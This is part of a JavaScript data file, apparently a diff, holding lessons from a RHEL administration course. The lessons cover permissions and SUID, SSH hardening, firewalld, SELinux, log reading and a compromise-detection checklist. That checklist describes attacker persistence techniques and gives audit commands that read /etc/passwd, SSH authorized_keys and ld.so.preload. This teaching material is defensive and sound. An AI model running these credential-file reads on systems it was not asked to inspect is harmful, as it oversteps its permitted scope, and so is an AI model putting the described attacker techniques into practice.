+{q:'Which command appends a user to a group?',o:['usermod -G','usermod -aG','useradd -g','groupadd -a'],a:1,w:'-aG appends.'}]},
+
+/* ---------------------------------------------------------------- D4 */
+{id:'d4',mod:'Module 2: Users and Permissions',day:4,title:'File Permissions, ACL, umask and SUID',time:'90 min',
+videos:[['StarAgile Linux course: permissions class',null],['RH124 Chapter 6: Controlling access to files',null],['Search YouTube: linux chmod chown suid sgid sticky bit explained','https://www.youtube.com/results?search_query=linux+chmod+chown+suid+sgid+sticky+bit+explained']],
+intro:String.raw`
+## Concept
+Every file has an owner, a group and three sets of permissions: **user (u), group (g), others (o)**. Each set has **r** (read=4), **w** (write=2), **x** (execute=1).
+~~~ text
+-rwxr-x---  1 alice devs 4096 Dec 16 10:00 deploy.sh
+ |||||||||
+ ||| |||  others: --- (nothing)
+ |||  group: r-x (5)  -> 4+0+1
+ user: rwx (7)
+First char: - file, d directory, l link
+~~~
+So the mode is **750**. On directories: r = list names, w = create/delete inside, x = enter (cd).
+
+## Special bits
+- **SUID (4xxx)** on an executable: it runs as the FILE OWNER (example {{/usr/bin/passwd}} runs as root). Attackers plant SUID root shells.
+- **SGID (2xxx)** on a directory: new files inherit the directory group (useful for team folders).
+- **Sticky bit (1xxx)** on a directory: only the owner can delete their files ({{/tmp}}).
+- **umask** removes permissions from new files. umask 022 gives files 644 and directories 755. Use 027 or 077 for sensitive servers.
+- **ACL** gives extra per-user rules beyond owner/group/others.
+`,
+concept:String.raw`
+## Production use case
+- Website files: owned by {{deploy:nginx}}, mode 750/640, so Nginx can read but not write. A hacked website cannot overwrite its own code.
+- {{.env}}, DB passwords and SSL private keys: mode **600**, owner is the service user.
+- {{~/.ssh}} must be 700 and {{authorized_keys}} 600, or SSH refuses keys.
+- Security audit: world-writable files and unexpected SUID binaries.
+`,
+why:'',
+commands:String.raw`
+~~~ bash
+chmod 640 file ; chmod u+x,g-w,o-rwx file ; chmod -R 750 /var/www/site
+chown deploy:nginx file ; chown -R deploy:nginx /var/www/site
+chgrp devs shared/
+umask ; umask 027
+setfacl -m u:alice:rwx /srv/data ; setfacl -x u:alice /srv/data
+getfacl /srv/data
+ls -ld /tmp ; stat file
+# security audits
+find / -xdev -perm -4000 -type f 2>/dev/null          # SUID files
+find / -xdev -type f -perm -0002 2>/dev/null          # world-writable files
+find / -xdev -nouser -o -nogroup 2>/dev/null          # files with no owner
+~~~
+### Options explained
+- {{chmod u+x}} add execute for user. {{u g o a}} = user, group, others, all. {{+ - =}} add, remove, set. {{-R}} recursive (use carefully).
+- Numeric: 7=rwx, 6=rw-, 5=r-x, 4=r--, 0=none. 640 = owner rw, group r, others none.
+- {{chown user:group}} change owner and group. {{-R}} recursive. {{-h}} change the symlink itself.
+- {{setfacl -m}} modify. {{-x}} remove an entry. {{-b}} remove all ACLs. {{-d}} default ACL for new files. {{-R}} recursive. {{+}} at the end of {{ls -l}} mode means an ACL exists.
+- {{find -perm -4000}} SUID set. {{-perm -0002}} world-writable. {{-xdev}} do not cross into other filesystems.
+!! Never run {{chmod -R 777}} to "fix" a problem. It gives every user and every hacked service write access. Find the real owner/group problem instead.
+`,
+labs:String.raw`
+~~~ bash
+mkdir -p ~/perm-lab && cd ~/perm-lab
+touch secret.txt && chmod 600 secret.txt && ls -l secret.txt
+sudo -u nobody cat secret.txt             # Permission denied (expected)
+umask 077 ; touch t1 ; mkdir d1 ; ls -ld t1 d1    # 600 and 700
+umask 022
+mkdir shared && sudo groupadd -f devs && sudo chgrp devs shared
+sudo chmod 2770 shared ; ls -ld shared    # SGID: drwxrws---
+setfacl -m u:$USER:rwx shared ; getfacl shared
+# audit
+find / -xdev -perm -4000 -type f 2>/dev/null | head -20
+~~~
+Normal SUID files on RHEL include {{passwd}}, {{sudo}}, {{su}}, {{mount}}, {{chage}}. A SUID file in {{/tmp}}, {{/home}} or {{/dev/shm}} is almost certainly an attack.
+`,
+labChecks:['Create a 600 file and prove another user cannot read it','Demonstrate umask 077 vs 022','Create an SGID shared directory','Run the SUID audit and save the baseline list to a file'],
+mistakes:String.raw`
+- chmod 777 on web folders.
+- Nginx gets 403 or 502 because the parent directory lacks execute (x) for the nginx user, or SELinux is blocking (Day 7).
+- Forgetting directories need x to enter.
+- SSH key ignored because ~/.ssh is group-writable.
+- Using {{chmod -R}} on / or /etc.
+`,
+interview:[
+['What does chmod 750 mean?','Owner rwx, group r-x, others no access.'],
+['What is SUID and why is it risky?','The program runs with the owner\'s privileges (often root). A vulnerable or planted SUID file gives privilege escalation.'],
+['What is umask?','A mask that removes permissions from newly created files and directories; 022 gives 644 files and 755 directories.'],
+['What is the sticky bit for?','On a shared directory like /tmp, only the file owner or root can delete a file.'],
+['When use ACLs instead of chmod?','When one extra specific user or group needs access without changing owner/group/others.']],
+assignment:String.raw`
+1. Create /srv/site owned by deploy:nginx with mode 750; files 640. Explain each choice.
+2. Run the SUID and world-writable audits; save output to {{baseline-suid.txt}} (you will compare later in the hack-detection lesson).
+3. Make ~/.ssh with the right permissions and explain why SSH needs them.
+`,
+quiz:[
+{q:'What is mode 640 for a file?',o:['owner rw, group r, others none','everyone rw','owner rwx only','owner r only'],a:0,w:'6=rw, 4=r, 0=none.'},
+{q:'A SUID file found in /tmp is...',o:['Normal','Highly suspicious','Required by Nginx','A log file'],a:1,w:'Legitimate SUID binaries live in system directories.'},
+{q:'umask 077 creates files with...',o:['644','600','777','755'],a:1,w:'077 strips everything from group and others.'},
+{q:'Best permission for an SSL private key?',o:['777','644','600','666'],a:2,w:'Only the owner should read it.'}]},
+
+/* ---------------------------------------------------------------- D5 */
+{id:'d5',mod:'Module 2 and 7: Access and Security',day:5,title:'SSH Keys and SSH Hardening',time:'90 min',
+videos:[['StarAgile Linux course: SSH class',null],['RH124: Accessing remote systems (SSH)',null],['Search YouTube: SSH key authentication and hardening sshd_config RHEL','https://www.youtube.com/results?search_query=ssh+key+authentication+sshd_config+hardening+rhel+9']],
+intro:String.raw`
+## Concept
+**SSH** (port 22) is the encrypted remote door to your server. On the public internet, bots try thousands of logins per day against it. It is the #1 attacked service.
+- **Password login:** guessable, can be brute-forced.
+- **Key login:** you hold a private key (never shared); the server stores your public key in {{~/.ssh/authorized_keys}}. Proof is mathematical; there is no password to guess.
+- **Hardening:** disable password login, disable direct root login, allow only listed users, and limit who can reach port 22.
+`,
+concept:String.raw`
+## Production design for your 3 servers
+- Only the **web server** (or a small bastion) is reachable from the internet. App and DB servers accept SSH only from the private subnet / bastion, via security groups.
+- Each admin has their own key. When someone leaves, remove their key line.
+- Port 22 limited to office/VPN IPs in the IBM Cloud security group (best protection), plus fail2ban (Day 11) for the rest.
+`,
+why:'',
+commands:String.raw`
+~~~ bash
+# on YOUR laptop
+ssh-keygen -t ed25519 -C "alice-laptop"        # creates ~/.ssh/id_ed25519 and .pub
+ssh-copy-id -i ~/.ssh/id_ed25519.pub alice@SERVER
+ssh -i ~/.ssh/id_ed25519 alice@SERVER
+
+# on the SERVER: harden (use a drop-in file)
+sudo tee /etc/ssh/sshd_config.d/01-hardening.conf <<'EOF'
+PermitRootLogin no
+PasswordAuthentication no
+PubkeyAuthentication yes
+MaxAuthTries 3
+LoginGraceTime 30
+AllowUsers alice bob
+ClientAliveInterval 300
+ClientAliveCountMax 2
+EOF
+sudo sshd -t                     # test config: no output = OK
+sudo systemctl reload sshd
+sudo sshd -T | grep -E "permitrootlogin|passwordauthentication|allowusers"
+~~~
+### Options explained
+- {{ssh-keygen -t ed25519}} modern, short, strong key type. {{-C}} comment label. {{-f}} file name. Always set a **passphrase**.
+- {{ssh-copy-id -i}} append your public key to the server's authorized_keys.
+- {{PermitRootLogin no}} nobody logs in directly as root. {{PasswordAuthentication no}} keys only. {{AllowUsers}} only these users. {{MaxAuthTries}} attempts per connection.
+- {{sshd -t}} syntax test. {{sshd -T}} show the effective settings after all files are merged.
+- RHEL 9 reads {{/etc/ssh/sshd_config.d/*.conf}} **before** the main file, and the **first value wins**. That is why we name our file {{01-hardening.conf}}: it is read before {{50-redhat.conf}}.
+!! Keep your current SSH session OPEN, run {{sshd -t}}, reload, then test a NEW session in a second window. If the new login fails, fix it from the still-open session. Disable password login only after you have confirmed key login works.
+!! If you change the SSH port on RHEL you must also tell SELinux and the firewall: {{semanage port -a -t ssh_port_t -p tcp 2222}} and {{firewall-cmd --permanent --add-port=2222/tcp}}. A non-standard port only reduces log noise; it is not real protection.
+`,
+labs:String.raw`
+~~~ bash
+# Lab (practice VM)
+ssh-keygen -t ed25519 -C "lab-key"
+ssh-copy-id alice@VM_IP
+ssh alice@VM_IP "hostname"                  # no password prompt
+# server side: apply hardening file from above, then:
+sudo sshd -T | grep -i passwordauth
+# new terminal test: password login must now FAIL
+ssh -o PubkeyAuthentication=no alice@VM_IP
+# view attacks (public VSI only)
+sudo grep "Failed password" /var/log/secure | tail
+sudo journalctl -u sshd --since "1 hour ago" | tail
+~~~
+`,
+labChecks:['Generate an ed25519 key with a passphrase and log in with it','Apply hardening drop-in and confirm password login is refused','Test with sshd -t before every reload','Check /var/log/secure for failed logins'],
+mistakes:String.raw`
+- Disabling passwords before testing keys, then locking yourself out (recover through the IBM Cloud VNC/serial console).
+- {{~/.ssh}} 700 and {{authorized_keys}} 600; wrong permissions make sshd ignore the key.
+- Editing /etc/ssh/sshd_config but a drop-in file overrides it (check with {{sshd -T}}).
+- Copying private keys to servers or committing them to GitHub. **Never put keys, passwords or IPs in a public repo.**
+- Sharing one key between people.
+`,
+interview:[
+['Why are SSH keys safer than passwords?','Keys cannot be guessed or brute-forced like passwords, and the private key never leaves your machine.'],
+['What should you disable in sshd_config first?','PermitRootLogin and PasswordAuthentication (after confirming key login works).'],
+['How do you safely apply an SSH config change?','Keep a session open, run sshd -t, reload, test a new session.'],
+['Where are SSH login attempts logged on RHEL?','/var/log/secure and journalctl -u sshd.'],
+['You changed SSH port to 2222 and cannot connect on RHEL. Why?','Firewalld and SELinux must also allow it: firewall-cmd add-port and semanage port -a -t ssh_port_t.']],
+assignment:String.raw`
+1. Set up key login to your practice VM from your laptop and harden sshd with the drop-in above.
+2. Ask a friend (or another VM) to try a password login and show the failure in the logs.
+3. Write down the exact steps to regain access if you lock yourself out of an IBM Cloud VSI.
+`,
+quiz:[
+{q:'Which file stores the public keys allowed to log in?',o:['~/.ssh/known_hosts','~/.ssh/authorized_keys','/etc/shadow','~/.ssh/id_ed25519'],a:1,w:'authorized_keys on the server.'},
+{q:'Before reloading sshd you should...',o:['Reboot','Run sshd -t','Delete keys','Stop firewall'],a:1,w:'sshd -t validates config.'},
+{q:'Is changing the SSH port real security?',o:['Yes, complete','No, it only reduces noise','It disables root','It encrypts more'],a:1,w:'Port changes are obscurity, not protection.'},
+{q:'Which key must NEVER be shared?',o:['Public key','Private key','Host key fingerprint','known_hosts'],a:1,w:'The private key is your identity.'}]},
+
+/* ---------------------------------------------------------------- D6 */
+{id:'d6',mod:'Module 7: RHEL Security',day:6,title:'firewalld: Controlling Network Access',time:'75 min',
+videos:[['StarAgile Linux course: firewall class',null],['RH134 / RH124: Managing network security (firewalld)',null],['Search YouTube: firewalld RHEL 9 tutorial zones services ports','https://www.youtube.com/results?search_query=firewalld+rhel+9+tutorial+zones+services+ports']],
+intro:String.raw`
+## Concept
+A **firewall** allows or blocks network traffic by port, protocol and source. RHEL uses **firewalld**, a manager on top of the kernel's nftables.
+- **Zone:** a trust level for an interface. Default zone is {{public}} (only SSH and a few allowed).
+- **Service:** a named port set (http=80, https=443, ssh=22, mysql=3306).
+- **Runtime vs permanent:** changes without {{--permanent}} vanish at reload/reboot. Permanent changes need {{--reload}} to become active.
+- **Default deny:** anything not allowed is blocked. This is the safe model.
+
+## Two firewall layers on IBM Cloud VPC
+1. **Security groups / ACLs** (cloud level, outside the server).
+2. **firewalld** (inside the OS). Use both: if one is misconfigured the other still protects.
+`,
+concept:String.raw`
+## Production rules for the 3 servers
+- **Web:** allow 80, 443 from anywhere; SSH from admin IPs only.
+- **App:** allow 8080 only from the web server's private IP; no public access.
+- **DB:** allow 3306 only from the app server, ClickHouse 8123/9000 only from the app server. Redis 6379 only on localhost or the app subnet, never public.
+!! Docker publishes ports by writing its own firewall rules, and a container started with {{-p 6379:6379}} can be reachable from the internet even if firewalld "blocks" it. Publish to localhost: {{-p 127.0.0.1:6379:6379}}, or put it on a private Docker network without publishing.
+`,
+why:'',
+commands:String.raw`
+~~~ bash
+sudo systemctl enable --now firewalld
+sudo firewall-cmd --state
+sudo firewall-cmd --get-active-zones
+sudo firewall-cmd --list-all
+sudo firewall-cmd --permanent --add-service=http
+sudo firewall-cmd --permanent --add-service=https
+sudo firewall-cmd --permanent --add-port=8080/tcp
+sudo firewall-cmd --permanent --remove-service=cockpit
+sudo firewall-cmd --reload
+# allow MySQL only from one IP (rich rule)
+sudo firewall-cmd --permanent --add-rich-rule='rule family="ipv4" source address="10.0.2.10" port protocol="tcp" port="3306" accept'
+# block one attacker IP
+sudo firewall-cmd --permanent --add-rich-rule='rule family="ipv4" source address="203.0.113.77" drop'
+sudo firewall-cmd --reload
+sudo ss -tulpn          # what is listening (compare with the firewall)
+~~~
+### Options explained
+- {{--permanent}} save across reboot (does not apply live). {{--reload}} apply permanent config. {{--runtime-to-permanent}} save current live config.
+- {{--add-service}} / {{--remove-service}} by name. {{--add-port=8080/tcp}} by port and protocol.
+- {{--zone=NAME}} choose a zone (default zone if omitted). {{--get-default-zone}}.
+- {{--add-rich-rule}} fine rules: source address, port, action ({{accept}}, {{reject}}, {{drop}}). {{drop}} silently ignores; {{reject}} replies "refused".
+- {{--list-all}} shows services, ports, rich rules for the zone.
+`,
+labs:String.raw`
+~~~ bash
+# practice VM
+sudo dnf install -y nginx && sudo systemctl enable --now nginx
+curl -I http://localhost                         # works locally
+# from your laptop: curl http://VM_IP  -> should FAIL (firewall)
+sudo firewall-cmd --permanent --add-service=http && sudo firewall-cmd --reload
+# from laptop again: now works
+# prove the rule persists
+sudo reboot ; sudo firewall-cmd --list-all
+# test a block: add a drop rule for your laptop IP, test, then remove it
+sudo firewall-cmd --permanent --remove-rich-rule='rule family="ipv4" source address="YOUR_LAPTOP_IP" drop'
+~~~
+`,
+labChecks:['Open and close port 80 and prove it from another machine','Add a rich rule limiting a port to one source IP','Explain permanent vs runtime with a live demo','Compare ss -tulpn output with firewall-cmd --list-all'],
+mistakes:String.raw`
+- Adding a rule without {{--permanent}}: it works today, vanishes after reboot.
+- Adding permanent rule but forgetting {{--reload}}.
+- Opening a port in firewalld but the cloud security group still blocks it (or the reverse).
+- Service not listening: firewall is fine but {{ss -tulpn}} shows nothing on that port.
+- Stopping firewalld "to test" and forgetting to start it again.
+`,
+interview:[
+['Zone vs service in firewalld?','A zone is a trust level assigned to interfaces; a service is a predefined named set of ports allowed in a zone.'],
+['Why does a rule disappear after reboot?','It was added without --permanent.'],
+['How to allow MySQL only from the app server?','A rich rule with source address of the app server and port 3306 accept, or a security group rule.'],
+['drop vs reject?','drop silently discards packets; reject sends an error back to the sender.'],
+['Why can Docker bypass your firewall expectations?','Docker adds its own forwarding rules for published ports; bind to 127.0.0.1 or use internal networks.']],
+assignment:String.raw`
+1. Build the exact rule set for web, app and DB servers on paper (ports, sources).
+2. Implement the web-server rules on your practice VM and test from outside.
+3. Run {{sudo ss -tulpn}} and justify each listening port: needed or not?
+`,
+quiz:[
+{q:'Which command makes a rule survive reboot?',o:['--runtime','--permanent (then --reload)','--save-all','restart network'],a:1,w:'Use --permanent and reload.'},
+{q:'Default behavior for unlisted traffic?',o:['Allowed','Denied','Logged only','Redirected'],a:1,w:'Default deny.'},
+{q:'Database port exposed to 0.0.0.0/0 is...',o:['Fine','A major risk','Required','Faster'],a:1,w:'DBs must be reachable only from the app tier.'},
+{q:'Safest way to publish Redis from Docker?',o:['-p 6379:6379','-p 127.0.0.1:6379:6379 or no publish','--privileged','--net host'],a:1,w:'Bind to localhost or use a private network.'}]},
+
+/* ---------------------------------------------------------------- D7 */
+{id:'d7',mod:'Module 7: RHEL Security',day:7,title:'SELinux: The Second Lock on RHEL',time:'90 min',
+videos:[['StarAgile Linux course: SELinux class',null],['RH134: Managing SELinux security',null],['Search YouTube: SELinux RHEL 9 beginner contexts booleans','https://www.youtube.com/results?search_query=selinux+rhel+9+beginner+contexts+booleans+semanage']],
+intro:String.raw`
+## Concept
+Normal permissions (Day 4) are **discretionary**: the owner decides. **SELinux** is **mandatory access control**: the kernel enforces a policy even against root. Each process and file has a **label (context)**: {{user:role:type:level}}. The **type** matters most. Policy says "a process of type {{httpd_t}} may read files of type {{httpd_sys_content_t}} and nothing else."
+
+Why it saves you: if your Nginx or a web app is exploited, SELinux stops it from reading {{/etc/shadow}}, SSH keys or the database folder, even if file permissions would allow it.
+
+## Modes
+- **Enforcing:** blocks and logs. (Production default.)
+- **Permissive:** only logs. Use for short troubleshooting.
+- **Disabled:** off. Needs reboot. Never do this on production.
+`,
+concept:String.raw`
+## The two problems you will meet constantly
+1. **Wrong file label:** you copied a site into {{/srv/web}} and Nginx gives 403. Fix with {{semanage fcontext}} and {{restorecon}}.
+2. **Boolean off:** Nginx as reverse proxy gets **502 Bad Gateway** to your Spring Boot app because SELinux blocks outbound connections. Fix: {{setsebool -P httpd_can_network_connect on}}.
+Also non-standard ports (Nginx on 8081, SSH on 2222) must be labeled.
+TIP **Rule: never disable SELinux to "fix" an error. Read the denial, apply the small correct fix.**
+`,
+why:'',
+commands:String.raw`
+~~~ bash
+getenforce ; sestatus
+sudo setenforce 0            # permissive until reboot (test only)
+sudo setenforce 1            # back to enforcing
+ls -Z /var/www ; ps -eZ | grep nginx ; id -Z
+# fix labels for a custom web root
+sudo semanage fcontext -a -t httpd_sys_content_t "/srv/web(/.*)?"
+sudo restorecon -Rv /srv/web
+# booleans
+getsebool -a | grep httpd
+sudo setsebool -P httpd_can_network_connect on
+# ports
+sudo semanage port -l | grep http_port_t
+sudo semanage port -a -t http_port_t -p tcp 8081
+# read denials
+sudo ausearch -m avc -ts recent
+sudo dnf install -y setroubleshoot-server policycoreutils-python-utils
+sudo sealert -a /var/log/audit/audit.log
+~~~
+### Options explained
+- {{ls -Z}} / {{ps -Z}} show contexts. {{id -Z}} your own context.
+- {{semanage fcontext -a -t TYPE "PATH(/.*)?"}} add a labeling rule (regex path). {{-l}} list rules. {{-d}} delete.
+- {{restorecon -R -v}} apply rules recursively and verbosely. Do not use {{chcon}} for permanent fixes (lost on relabel).
+- {{setsebool -P}} **-P = permanent**. Without it the change is lost at reboot.
+- {{ausearch -m avc -ts recent}} AVC = access vector cache denial messages from the last 10 minutes. {{-ts today}} for today.
+- {{/etc/selinux/config}} sets the boot mode ({{SELINUX=enforcing}}).
+`,
+labs:String.raw`
+~~~ bash
+# Lab 1: label problem
+sudo mkdir -p /srv/web && echo "hello" | sudo tee /srv/web/index.html
+# point nginx root to /srv/web, reload, curl localhost  -> 403
+ls -Z /srv/web/index.html                 # wrong type
+sudo ausearch -m avc -ts recent | tail
+sudo semanage fcontext -a -t httpd_sys_content_t "/srv/web(/.*)?"
+sudo restorecon -Rv /srv/web ; curl -I localhost    # 200
+
+# Lab 2: boolean problem (reverse proxy)
+# nginx proxy_pass http://127.0.0.1:8080; with a test app listening -> 502
+sudo setsebool -P httpd_can_network_connect on
+~~~
+`,
+labChecks:['Reproduce the 403 label problem and fix with semanage + restorecon','Reproduce the 502 boolean problem and fix with setsebool -P','Read one AVC denial with ausearch','Explain why disabling SELinux is the wrong fix'],
+mistakes:String.raw`
+- Setting {{SELINUX=disabled}} as the first reaction.
+- Using {{chcon}}, which does not survive a full relabel.
+- Forgetting {{-P}} on setsebool.
+- Moving (mv) files from /home to the web root: they keep the old label; copying (cp) gets the new directory label.
+- Not checking audit.log for the denial before guessing.
+`,
+interview:[
+['What is SELinux?','A kernel mandatory access control system that limits what each process can access using labels, even for root.'],
+['Nginx returns 502 to a local Java app on RHEL; permissions are fine. What do you check?','SELinux boolean httpd_can_network_connect, plus the app is listening and the firewall/backend port is right.'],
+['restorecon vs chcon?','restorecon applies the policy default; chcon is a temporary manual change.'],
+['How do you read SELinux denials?','ausearch -m avc -ts recent, or sealert -a /var/log/audit/audit.log.'],
+['Enforcing vs permissive?','Enforcing blocks and logs; permissive only logs.']],
+assignment:String.raw`
+1. Host a site from {{/srv/site1}} in Nginx with SELinux enforcing, labeled correctly.
+2. Make Nginx proxy to a dummy backend on port 8080 and fix the 502 using the boolean.
+3. Write a 5-step SELinux troubleshooting checklist in your own words.
+`,
+quiz:[
+{q:'What is the correct response to an SELinux denial?',o:['Disable SELinux','Read the AVC and apply the minimal fix','Reinstall Nginx','chmod 777'],a:1,w:'Diagnose and apply the specific rule or label.'},
+{q:'Which boolean allows Nginx to connect to a backend app?',o:['httpd_enable_cgi','httpd_can_network_connect','nis_enabled','ssh_sysadmin'],a:1,w:'This allows outbound connections from httpd_t.'},
+{q:'What does -P do in setsebool?',o:['Print','Permanent','Policy check','Port'],a:1,w:'-P survives reboot.'},
+{q:'Which command re-applies default labels?',o:['restorecon -Rv','chmod','setenforce','getenforce'],a:0,w:'restorecon uses the policy file context rules.'}]},
+
+/* ---------------------------------------------------------------- D8 */
+{id:'d8',mod:'Module 3 and 12: Logs and Troubleshooting',day:8,title:'Logs, journald and Reading the Evidence',time:'75 min',
+videos:[['StarAgile Linux course: services and logs class',null],['RH124 Chapter 10: Analyzing and storing logs',null],['Search YouTube: journalctl tutorial RHEL','https://www.youtube.com/results?search_query=journalctl+tutorial+rhel+9+systemd+logs']],
+intro:String.raw`
+## Concept
+Logs are the black box of your server. In a hack or an outage, logs answer who, what, when, from where.
+- **journald** (systemd) collects logs from all services; read with {{journalctl}}.
+- **Text logs** in {{/var/log}}: {{secure}} (SSH, sudo, logins), {{messages}} (general), {{audit/audit.log}} (SELinux and audit), {{nginx/access.log}} and {{error.log}}, {{dnf.log}}, {{cron}}.
+- Journal may be in memory only. Make it persistent: {{sudo mkdir -p /var/log/journal && sudo systemctl restart systemd-journald}} so logs survive reboot.
+- **Attackers delete logs.** Production servers should send logs to another place (central syslog, IBM Cloud Logs, or at least copies).
+`,
+concept:String.raw`
+## Production use
+- 502/504 in Nginx: {{error.log}} shows "connect() failed (111: Connection refused)" = backend down, or "upstream timed out" = backend slow.
+- Service will not start: {{journalctl -u nginx -xe}}.
+- Hack suspicion: {{/var/log/secure}} for new logins and sudo, {{last}} for login history, {{audit.log}} for changes.
+`,
+why:'',
+commands:String.raw`
+~~~ bash
+sudo journalctl -u sshd --since "1 hour ago"
+sudo journalctl -u nginx -n 50 --no-pager
+sudo journalctl -p err -b                 # errors since boot
+sudo journalctl -f -u nginx               # follow live
+sudo journalctl --since "2026-12-15 22:00" --until "2026-12-16 02:00"
+sudo tail -f /var/log/secure
+sudo grep "Accepted" /var/log/secure | tail          # successful logins
+sudo grep "Failed password" /var/log/secure | tail   # failed logins
+sudo grep "Failed password" /var/log/secure | awk '{print $(NF-3)}' | sort | uniq -c | sort -rn | head
+last -ai | head ; sudo lastb | head ; lastlog | head ; w
+sudo awk '{print $9}' /var/log/nginx/access.log | sort | uniq -c | sort -rn      # HTTP status counts
+sudo awk '{print $1}' /var/log/nginx/access.log | sort | uniq -c | sort -rn | head # top client IPs
+~~~
+### Options explained
+- {{journalctl -u UNIT}} one service. {{-n 50}} last 50 lines. {{-f}} follow. {{-b}} this boot ({{-b -1}} previous boot). {{-p err}} priority error and worse. {{--since}} {{--until}} time window. {{-x}} add explanations. {{--no-pager}} print all.
+- {{last -a}} show the host column last; {{-i}} show IP numbers. {{lastb}} = **b**ad (failed) logins, needs root.
+- In {{awk '{print $(NF-3)}'}} {{NF}} is the number of fields in the line; {{$(NF-3)}} is the 4th field from the end, the IP in "Failed password ... from IP port N ssh2".
+`,
+labs:String.raw`
+~~~ bash
+sudo mkdir -p /var/log/journal && sudo systemctl restart systemd-journald
+sudo systemctl stop nginx ; sudo systemctl start nginx
+sudo journalctl -u nginx -n 10 --no-pager
+# generate failed logins from another machine: ssh wronguser@VM_IP (3 times)
+sudo grep "Failed password" /var/log/secure | tail -5
+# top attackers table
+sudo grep "Failed password" /var/log/secure | awk '{print $(NF-3)}' | sort | uniq -c | sort -rn | head
+# disk full by logs?
+sudo du -sh /var/log/* | sort -h | tail
+~~~
+`,
+labChecks:['Make the journal persistent and verify survives a reboot','Find your own successful and failed logins in /var/log/secure','Produce a ranked list of top client IPs in an Nginx access log','Explain what 111 (refused) vs timed out means in the Nginx error log'],
+mistakes:String.raw`
+- Journal not persistent: after reboot the evidence is gone.
+- {{/var}} full because logs never rotate (check {{logrotate}}, {{docker logs}} size limits).
+- Looking only at Nginx logs and not at the app/service log.
+- Not looking at time zones: use {{timedatectl}}, keep servers in one zone (UTC) so logs line up.
+- Not shipping logs off the server.
+`,
+interview:[
+['Where do you see SSH login attempts on RHEL?','/var/log/secure and journalctl -u sshd.'],
+['How do you read logs of a failed service?','journalctl -u SERVICE -xe, or -n 100 --no-pager.'],
+['How to list the top IPs hitting Nginx?','awk \'{print $1}\' access.log | sort | uniq -c | sort -rn | head'],
+['Why ship logs to another server?','Attackers delete local logs; remote copies keep the evidence.'],
+['What does lastb show?','Failed login attempts, from /var/log/btmp.']],
+assignment:String.raw`
+1. Write one command that shows the top 10 IPs with failed SSH logins in the last day.
+2. Find the largest log file on your VM and explain how rotation controls its size.
+3. Make journal persistent and prove it by reboot.
+`,
+quiz:[
+{q:'Where are SSH and sudo events on RHEL?',o:['/var/log/auth.log','/var/log/secure','/var/log/dmesg','/etc/log'],a:1,w:'RHEL uses /var/log/secure.'},
+{q:'journalctl -u nginx -f does what?',o:['Fixes nginx','Follows nginx logs live','Flushes logs','Filters by file'],a:1,w:'-f follows.'},
+{q:'Which command shows failed logins?',o:['lastb','last','uptime','who'],a:0,w:'lastb reads btmp (bad logins).'},
+{q:'Why keep a remote copy of logs?',o:['Speed','Attackers erase local logs','Smaller disks','Cron needs it'],a:1,w:'Evidence survives compromise.'}]},
+
+/* ---------------------------------------------------------------- D9 */
+{id:'d9',mod:'Security: Detection',day:9,title:'How Do I Know I Am Hacked? Detection Checklist',time:'90 min',
+videos:[['Use the Practice Terminal tab: Compromised server drill',null],['Search YouTube: linux server compromised how to check','https://www.youtube.com/results?search_query=linux+server+compromised+how+to+check+incident+response'],['Red Hat security hardening guide (RHEL 9)','https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/9/html/security_hardening/index']],
+intro:String.raw`
+## How servers usually get hacked (know the enemy)
+- **Weak or reused SSH password** brute-forced by bots (very common).
+- **Exposed services with no password:** Redis 6379, MySQL 3306, Docker API 2375, Elasticsearch, ClickHouse 8123 open to the internet.
+- **Unpatched software:** old Spring/Log4j libraries, old Nginx, old PHP/WordPress plugins.
+- **Leaked secrets:** SSH keys, {{.env}}, API tokens pushed to public GitHub.
+- **Vulnerable web app:** file upload, SQL injection, remote code execution.
+- **Stolen admin laptop or ex-employee key.**
+
+## What attackers do after entry
+1. Add persistence: **cron job**, **systemd service**, **new SSH key**, **new user**, modified {{.bashrc}}.
+2. Download tools into {{/tmp}}, {{/dev/shm}}, {{/var/tmp}}.
+3. Run a **crypto miner** (100% CPU), start a **botnet/DDoS**, steal databases, or encrypt files (ransomware).
+4. Hide: delete logs, rename processes like {{kworker}}, replace {{ps}}/{{ss}}.
+`,
+concept:String.raw`
+## Signs of compromise (symptoms)
+- CPU pegged at 100% with no business reason; fans/cost spikes.
+- Unknown outbound connections, high network traffic.
+- Unknown users, UID-0 accounts, new SSH keys, strange cron jobs.
+- Logins from countries or times you do not expect.
+- Modified system binaries, missing or truncated logs.
+- Website defaced, strange redirects, new files in web folders.
+- Services stopped, firewall/SELinux turned off.
+TIP Practise this on the **Practice Terminal** tab with the "Compromised server" mode: find all 10 clues.
+`,
+why:'',
+commands:String.raw`
+~~~ bash
+# 1. Who is here / who was here
+w ; last -ai | head -20 ; sudo lastb | head
+sudo grep -E "Accepted|session opened" /var/log/secure | tail -30
+
+# 2. Processes and network
+ps aux --sort=-%cpu | head -10
+ps auxwwf | less
+sudo ss -tnp                   # live connections with owning process
+sudo ss -tulpn                 # listening ports
+sudo ls -l /proc/PID/exe       # real binary behind a process
+sudo lsof -p PID
+
+# 3. Persistence
+sudo crontab -l ; for u in $(cut -d: -f1 /etc/passwd); do sudo crontab -u $u -l 2>/dev/null | sed "s/^/$u: /"; done
+ls -la /etc/cron.d /etc/cron.daily /var/spool/cron
+systemctl list-unit-files --state=enabled | less
+systemctl list-timers --all
+cat ~/.ssh/authorized_keys /root/.ssh/authorized_keys
+awk -F: '$3==0{print $1}' /etc/passwd
+sudo cat /etc/ld.so.preload 2>/dev/null          # normally missing/empty
+
+# 4. Suspicious files
+sudo find /tmp /var/tmp /dev/shm -type f -executable 2>/dev/null
+sudo find / -xdev -newermt "3 days ago" -type f 2>/dev/null | grep -vE "^/(proc|sys|run|var/log|var/lib)" | head -50
+sudo find / -xdev -perm -4000 -type f 2>/dev/null > suid-now.txt ; diff baseline-suid.txt suid-now.txt
+
+# 5. RHEL package integrity: did system files change?
+sudo rpm -Va | grep -E "^..5" | head -30
+~~~
+### Options explained
+- {{ps aux --sort=-%cpu}} sort by CPU, highest first. {{ps auxwwf}} full-width command lines with a process tree (f = forest).
+- {{ss -t}} TCP, {{-u}} UDP, {{-l}} listening, {{-p}} process, {{-n}} numbers (no DNS), {{-a}} all. {{ss -tnp}} = established TCP with the process.
+- {{/proc/PID/exe}} link to the real binary; if it says {{(deleted)}} the malware removed its own file but is still running.
